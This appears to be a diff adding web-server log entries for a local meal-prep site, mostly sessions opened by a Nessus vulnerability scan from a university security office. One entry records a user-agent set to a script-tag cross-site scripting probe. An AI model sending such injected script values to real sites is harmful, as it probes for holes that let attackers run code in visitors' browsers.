@@ -381,3 +381,373 @@
 [2026-03-14 03:44:08] REQ | method=GET | host=localhost:8888 | uri=/faq | ip=::1 | sid=ap1kf3cdoj42bvrq68opgk8e4u | cookie=ap1kf3cdoj42bvrq68opgk8e4u
 [2026-03-25 16:43:41] SESSION_STARTED | session_id=sobcnld4fic8r9kgu419df96t6 | IP=::1 | HOST=localhost:8888 | UA=Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/26.2 Safari/605.1.15
 [2026-03-25 16:43:41] CSRF_TOKEN_CREATED | session_id=sobcnld4fic8r9kgu419df96t6
+[2026-03-25 16:53:58] REQ | method=GET | host=localhost:8888 | uri=/our-menus/weekly-meal-prep | ip=::1 | sid=4lkjbtcg21o20qmput84jdjlmv | cookie=4lkjbtcg21o20qmput84jdjlmv
+[2026-03-27 09:28:35] SESSION_STARTED | session_id=6los6v45m9iqcrtna9ispgbleq | IP=146.6.161.60 | HOST=UNKNOWN | UA=UNKNOWN
+[2026-03-27 09:28:35] CSRF_TOKEN_CREATED | session_id=6los6v45m9iqcrtna9ispgbleq
+[2026-03-27 09:28:52] SESSION_STARTED | session_id=gisafprdb3qleousclutcurkbg | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:52] CSRF_TOKEN_CREATED | session_id=gisafprdb3qleousclutcurkbg
+[2026-03-27 09:28:56] SESSION_STARTED | session_id=5kuj8pq9pru37m8u64t01f838k | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:56] CSRF_TOKEN_CREATED | session_id=5kuj8pq9pru37m8u64t01f838k
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=vo0tmvf0bhcn0dibi59p1u34ji | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=vo0tmvf0bhcn0dibi59p1u34ji
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=eifaemrfhlj2ovon4fibavb8ul | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=eifaemrfhlj2ovon4fibavb8ul
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=lgkvkt5ts4m85cc1f8ne3n1euc | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=lgkvkt5ts4m85cc1f8ne3n1euc
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=itsg1fss38sbaat07vq3tb8snm | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=itsg1fss38sbaat07vq3tb8snm
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=f0a80nfksnt5k7hm1alnm3gqnj | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=f0a80nfksnt5k7hm1alnm3gqnj
+[2026-03-27 09:28:57] SESSION_STARTED | session_id=23pbjb6903d66hslb6uhn30b1a | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:57] CSRF_TOKEN_CREATED | session_id=23pbjb6903d66hslb6uhn30b1a
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=6q1fnfvg1us7q66ut4fn92q4ns | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=6q1fnfvg1us7q66ut4fn92q4ns
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=bhfcoj8h89gcf6bi9cin8roh11 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=bhfcoj8h89gcf6bi9cin8roh11
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=6jrm8vt8tabt7t57e4lrol8of6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=6jrm8vt8tabt7t57e4lrol8of6
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=055nmn4m5keke7s6vfb081rgt5 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=055nmn4m5keke7s6vfb081rgt5
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=bo2njtcn8trqq9ig1ptoolias9 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=bo2njtcn8trqq9ig1ptoolias9
+[2026-03-27 09:28:58] SESSION_STARTED | session_id=4gufbt4t2trlfgvgj9or9mhi9o | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:28:58] CSRF_TOKEN_CREATED | session_id=4gufbt4t2trlfgvgj9or9mhi9o
+[2026-03-27 09:29:00] SESSION_STARTED | session_id=ddgv7e68it7qrhrbfql135ioi2 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:00] CSRF_TOKEN_CREATED | session_id=ddgv7e68it7qrhrbfql135ioi2
+[2026-03-27 09:29:00] SESSION_STARTED | session_id=lsjtg99qgalqc3cbrqoqq13723 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:00] CSRF_TOKEN_CREATED | session_id=lsjtg99qgalqc3cbrqoqq13723
+[2026-03-27 09:29:01] SESSION_STARTED | session_id=rprteu0s7rvohpk6j3i6a7lc4r | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:01] CSRF_TOKEN_CREATED | session_id=rprteu0s7rvohpk6j3i6a7lc4r
+[2026-03-27 09:29:01] SESSION_STARTED | session_id=3o5hs231vqp353se86br5nvpak | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:01] CSRF_TOKEN_CREATED | session_id=3o5hs231vqp353se86br5nvpak
+[2026-03-27 09:29:01] SESSION_STARTED | session_id=ue8fpgoeae1p1l1hi327vbppfq | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:01] CSRF_TOKEN_CREATED | session_id=ue8fpgoeae1p1l1hi327vbppfq
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=65erocclial57pq0m2kdedvda3 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=65erocclial57pq0m2kdedvda3
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=m3uljpct1acr8crm7fh8he7mbj | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=<script>foo</script>
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=m3uljpct1acr8crm7fh8he7mbj
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=qoj4vl761gf1hrtgemla9sq7fq | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=qoj4vl761gf1hrtgemla9sq7fq
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=vb1llb8iob6f0i369t5q6jdpe7 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=vb1llb8iob6f0i369t5q6jdpe7
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=3u0u4huok87p3djh7p1jm92ibq | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=3u0u4huok87p3djh7p1jm92ibq
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=3smm4hdl535ecr3fdu55mrkum6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=3smm4hdl535ecr3fdu55mrkum6
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=4s6upjh013qbfb5npjmvvho5c8 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=4s6upjh013qbfb5npjmvvho5c8
+[2026-03-27 09:29:02] SESSION_STARTED | session_id=e8kt0173dmmld97bcpsvig9rv6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:02] CSRF_TOKEN_CREATED | session_id=e8kt0173dmmld97bcpsvig9rv6
+[2026-03-27 09:29:03] SESSION_STARTED | session_id=rpmk63o94rdkrm37kcegdqhgpv | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:03] CSRF_TOKEN_CREATED | session_id=rpmk63o94rdkrm37kcegdqhgpv
+[2026-03-27 09:29:03] SESSION_STARTED | session_id=qcnrn6odimtrget40qm43sfa6c | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:03] CSRF_TOKEN_CREATED | session_id=qcnrn6odimtrget40qm43sfa6c
+[2026-03-27 09:29:04] SESSION_STARTED | session_id=p8jls9p23m6fsec0jrp7ih3umr | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:04] CSRF_TOKEN_CREATED | session_id=p8jls9p23m6fsec0jrp7ih3umr
+[2026-03-27 09:29:04] SESSION_STARTED | session_id=lntncld9sllfq8ls57ahctbrq4 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:04] CSRF_TOKEN_CREATED | session_id=lntncld9sllfq8ls57ahctbrq4
+[2026-03-27 09:29:05] SESSION_STARTED | session_id=hlb8f09iuelb3cmls6aft9mo35 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:05] CSRF_TOKEN_CREATED | session_id=hlb8f09iuelb3cmls6aft9mo35
+[2026-03-27 09:29:05] SESSION_STARTED | session_id=im7r0s8h3333uuduf9rptnai2f | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:05] CSRF_TOKEN_CREATED | session_id=im7r0s8h3333uuduf9rptnai2f
+[2026-03-27 09:29:05] SESSION_STARTED | session_id=afn4ecq1iergaed3a5jpf10hlh | IP=146.6.161.60 | HOST=172.29.225.168 | UA=NESSUS::SOAP
+[2026-03-27 09:29:05] CSRF_TOKEN_CREATED | session_id=afn4ecq1iergaed3a5jpf10hlh
+[2026-03-27 09:29:06] SESSION_STARTED | session_id=els6ckh7evnooimdrov3rg11c8 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:06] CSRF_TOKEN_CREATED | session_id=els6ckh7evnooimdrov3rg11c8
+[2026-03-27 09:29:06] SESSION_STARTED | session_id=9pc5mtoioarv63m40nr409jhg6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:06] CSRF_TOKEN_CREATED | session_id=9pc5mtoioarv63m40nr409jhg6
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=sjgp88mrsg66tfh7begloqmvuc | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=sjgp88mrsg66tfh7begloqmvuc
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=6tse9ldsd312i1c4oeelpdhr4o | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=6tse9ldsd312i1c4oeelpdhr4o
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=1ajtk67ahr9mb26pedd6ttsf1p | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=1ajtk67ahr9mb26pedd6ttsf1p
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=f9a83mnbvlhggbml9cqhkaiq2r | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=f9a83mnbvlhggbml9cqhkaiq2r
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=oq0olvp1v3su0h403h6tisb5em | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=oq0olvp1v3su0h403h6tisb5em
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=0psgu6fo92gbu7lhdu1e075391 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=0psgu6fo92gbu7lhdu1e075391
+[2026-03-27 09:29:07] SESSION_STARTED | session_id=d68hhtufijkdih8a5iomq4o49n | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:07] CSRF_TOKEN_CREATED | session_id=d68hhtufijkdih8a5iomq4o49n
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=p31bckgcn7sb29e02rg8ud5blh | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=p31bckgcn7sb29e02rg8ud5blh
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=nbai2050n6jmp8h3l53oidvkid | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=nbai2050n6jmp8h3l53oidvkid
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=coernsg2ddtdtsuom4gfb4pvt1 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=coernsg2ddtdtsuom4gfb4pvt1
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=4cf0lbjabut6creivt62up0elb | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=4cf0lbjabut6creivt62up0elb
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=4v7ab2ik771lr83e7u7g5p4rhn | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=4v7ab2ik771lr83e7u7g5p4rhn
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=jcbtopk04hmee0k1gtc42eo0c3 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=jcbtopk04hmee0k1gtc42eo0c3
+[2026-03-27 09:29:08] SESSION_STARTED | session_id=6fo3uakga72o7um40f2eggd7lq | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:08] CSRF_TOKEN_CREATED | session_id=6fo3uakga72o7um40f2eggd7lq
+[2026-03-27 09:29:09] REQ | method=GET | host=172.29.225.168:8888 | uri=/ | ip=146.6.161.60 | sid=a3h1kkcgt4rpj808a00rpe5g84 | cookie=NO_COOKIE
+[2026-03-27 09:29:09] SESSION_STARTED | session_id=a3h1kkcgt4rpj808a00rpe5g84 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:09] CSRF_TOKEN_CREATED | session_id=a3h1kkcgt4rpj808a00rpe5g84
+[2026-03-27 09:29:09] SESSION_STARTED | session_id=rdk3fnmhene53p3bjisdrosto5 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:09] CSRF_TOKEN_CREATED | session_id=rdk3fnmhene53p3bjisdrosto5
+[2026-03-27 09:29:09] SESSION_STARTED | session_id=he8ttq35acc5i7gjr4qk8v8r1u | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:09] CSRF_TOKEN_CREATED | session_id=he8ttq35acc5i7gjr4qk8v8r1u
+[2026-03-27 09:29:09] SESSION_STARTED | session_id=0n19nektavla73v647va560o73 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:09] CSRF_TOKEN_CREATED | session_id=0n19nektavla73v647va560o73
+[2026-03-27 09:29:10] SESSION_STARTED | session_id=93hkg0ouk2ke7q3r2i034k62v9 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:10] CSRF_TOKEN_CREATED | session_id=93hkg0ouk2ke7q3r2i034k62v9
+[2026-03-27 09:29:10] SESSION_STARTED | session_id=jrqns328cc4i4ej9bnd92h52rp | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:10] CSRF_TOKEN_CREATED | session_id=jrqns328cc4i4ej9bnd92h52rp
+[2026-03-27 09:29:11] SESSION_STARTED | session_id=8qnehmr6hp094278g7d08kqukq | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:11] CSRF_TOKEN_CREATED | session_id=8qnehmr6hp094278g7d08kqukq
+[2026-03-27 09:29:11] SESSION_STARTED | session_id=gm2if5dl8u8hkkvvi1j5ahp8p6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:11] CSRF_TOKEN_CREATED | session_id=gm2if5dl8u8hkkvvi1j5ahp8p6
+[2026-03-27 09:29:11] SESSION_STARTED | session_id=jimbdmgo4kovmg7vaoekl69akd | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:11] CSRF_TOKEN_CREATED | session_id=jimbdmgo4kovmg7vaoekl69akd
+[2026-03-27 09:29:11] SESSION_STARTED | session_id=ecjtd1u3aekn2slouvsv23it3q | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:11] CSRF_TOKEN_CREATED | session_id=ecjtd1u3aekn2slouvsv23it3q
+[2026-03-27 09:29:12] SESSION_STARTED | session_id=cu613a56m6j821vvuui4gr2bp9 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:12] CSRF_TOKEN_CREATED | session_id=cu613a56m6j821vvuui4gr2bp9
+[2026-03-27 09:29:12] SESSION_STARTED | session_id=bhaq0v9anr0bj587kmtp2eapfl | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:12] CSRF_TOKEN_CREATED | session_id=bhaq0v9anr0bj587kmtp2eapfl
+[2026-03-27 09:29:12] SESSION_STARTED | session_id=d6ova3bht8s96li93hvq4dpda0 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:12] CSRF_TOKEN_CREATED | session_id=d6ova3bht8s96li93hvq4dpda0
+[2026-03-27 09:29:16] SESSION_STARTED | session_id=qi9c0b8mjnof53av3p9lsktp7q | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:16] CSRF_TOKEN_CREATED | session_id=qi9c0b8mjnof53av3p9lsktp7q
+[2026-03-27 09:29:17] SESSION_STARTED | session_id=n8supsbq1700ne5o892rq9reba | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:17] CSRF_TOKEN_CREATED | session_id=n8supsbq1700ne5o892rq9reba
+[2026-03-27 09:29:17] SESSION_STARTED | session_id=igekhrrjlb9vrqj1kuf61cokta | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:17] CSRF_TOKEN_CREATED | session_id=igekhrrjlb9vrqj1kuf61cokta
+[2026-03-27 09:29:18] SESSION_STARTED | session_id=8ajlu7fi0l2gtbo90ef5p14ae6 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:18] CSRF_TOKEN_CREATED | session_id=8ajlu7fi0l2gtbo90ef5p14ae6
+[2026-03-27 09:29:19] SESSION_STARTED | session_id=2n5r308emtrp1etkk71fq9pdbd | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:19] CSRF_TOKEN_CREATED | session_id=2n5r308emtrp1etkk71fq9pdbd
+[2026-03-27 09:29:19] SESSION_STARTED | session_id=pnt7gklhpvv7fd8j4soq06f7dn | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:19] CSRF_TOKEN_CREATED | session_id=pnt7gklhpvv7fd8j4soq06f7dn
+[2026-03-27 09:29:19] SESSION_STARTED | session_id=thc07lelvbcgjk4bum1ptk66sp | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:19] CSRF_TOKEN_CREATED | session_id=thc07lelvbcgjk4bum1ptk66sp
+[2026-03-27 09:29:20] SESSION_STARTED | session_id=lcjjfmqb66cig8ge4nc6gsr3co | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:20] CSRF_TOKEN_CREATED | session_id=lcjjfmqb66cig8ge4nc6gsr3co
+[2026-03-27 09:29:21] SESSION_STARTED | session_id=t6ehpj63uld7dq58337qrv8tpc | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:21] CSRF_TOKEN_CREATED | session_id=t6ehpj63uld7dq58337qrv8tpc
+[2026-03-27 09:29:21] SESSION_STARTED | session_id=fgfqmb8fjfubkn8ep3f9ga7mn0 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:21] CSRF_TOKEN_CREATED | session_id=fgfqmb8fjfubkn8ep3f9ga7mn0
+[2026-03-27 09:29:21] SESSION_STARTED | session_id=o2mcdnfvif1h7uv38kp38of341 | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0) via UT Austin ISO Nessus
+[2026-03-27 09:29:21] CSRF_TOKEN_CREATED | session_id=o2mcdnfvif1h7uv38kp38of341
+[2026-03-27 09:29:21] SESSION_STARTED | session_id=tsij8dg39ucpst24blbnrcqd4u | IP=146.6.161.60 | HOST=172.29.225.168:8888 | UA=Nessus
+[2026-03-27 09:29:21] CSRF_TOKEN_CREATED | session_id=tsij8dg39ucpst24blbnrcqd4u
